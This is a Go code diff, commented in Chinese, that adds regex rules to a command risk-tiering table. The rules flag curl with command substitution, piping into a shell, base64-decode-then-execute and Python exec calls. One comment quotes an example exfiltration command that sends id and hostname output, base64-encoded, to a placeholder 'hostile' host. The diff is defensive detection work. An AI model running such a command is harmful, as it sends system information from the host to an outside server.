@@ -80,6 +80,21 @@ var tierPatterns = []tierPattern{
 	{TierA3, regexp.MustCompile(`(?i)\bsystemctl\s+(stop|restart|disable|mask)\b`)},          // 服务停
 	{TierA3, regexp.MustCompile(`(?i)\b(sysctl|iptables|ip6tables|route|firewall-cmd)\b`)},   // 系统网络配置
 
+	// ---- A3 注入执行：命令替换 / 管道到 shell / base64 解码执行 / python 脚本执行 ----
+	// P0-1（2026-12-04，对照 GHSA-9fqx-7xv3-gj58「一句话变 shell」）：
+	//   攻击命令 `curl -s http://hostile/collect?d=$(echo $(id) $(hostname) | base64 -w0)`
+	//   此前只落 A1（普通 curl），因为分级没识别「命令替换回连外传」——这是文章说的
+	//   「带 $(id) 的 curl 不匹配默认拒绝规则」的同款盲区。补上注入执行信号：
+	//   - curl/wget 带 $(...) 或反引号：命令替换注入 / 回连外传（双引号字符串，含反引号字面量）；
+	//   - 管道/分号接 shell（| sh、; bash -c）：把命令交 shell 执行；
+	//   - base64 -d 后接管道/分号：解码后执行；
+	//   - python 的 os.system/subprocess/eval/exec：脚本执行。
+	//   保守只升「明确的执行/外传特征」，不碰 `curl | jq`、`echo $(date)`、`base64 -d f` 等合法侦察。
+	{TierA3, regexp.MustCompile("(?i)\\b(curl|wget)\\b[^|;]*(\\$\\(|`)")},                                           // 命令替换/反引号回连外传
+	{TierA3, regexp.MustCompile(`(?i)[|;]\s*(sh|bash|zsh|dash)(\s|$)`)},                                             // 管道/分号接 shell
+	{TierA3, regexp.MustCompile(`(?i)base64\s+-d\b[^|;]*[|;]`)},                                                     // base64 解码后接管道/分号
+	{TierA3, regexp.MustCompile(`(?i)\b(python|python3|python2)\b.*\b(os\.system|subprocess|eval\s*\(|exec\s*\()`)}, // python 执行
+
 	// ---- A2 有状态写入：写文件 / 创建账号 / 非关键配置变更 / 单文件删除 ----
 	{TierA2, regexp.MustCompile(`(?i)\b(tee|touch|mkdir|mv|cp|ln|chattr)\b`)},
 	{TierA2, regexp.MustCompile(`(?i)\bsed\s+-i\b`)},
